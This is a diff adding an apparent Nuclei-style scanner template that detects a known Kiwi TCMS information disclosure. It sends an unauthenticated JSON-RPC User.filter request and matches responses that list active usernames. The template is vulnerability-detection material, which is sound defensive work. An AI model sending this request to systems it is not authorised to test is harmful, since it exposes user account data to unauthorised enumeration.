@@ -1,0 +1,43 @@
+id: kiwitcms-json-rpc
+name: Kiwi TCMS Information Disclosure
+author: act1on3
+severity: high
+description: Internal info exposed in Kiwi TCMS.
+tags:
+- kiwitcms
+- exposure
+- misconfig
+- hackerone
+- vuln
+- nuclei
+references:
+- https://hackerone.com/reports/968402
+- https://kiwitcms.org/blog/kiwi-tcms-team/2020/08/23/kiwi-tcms-86/
+- https://github.com/act1on3/nuclei-templates/blob/master/vulnerabilities/kiwi-information-disclosure.yaml
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /json-rpc/ HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+    Accept-Encoding: gzip, deflate
+
+
+    {"jsonrpc":"2.0","method":"User.filter","id": 1,"params":{"query":{"is_active":true}}}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - result
+    - username
+    - jsonrpc
+    - is_active
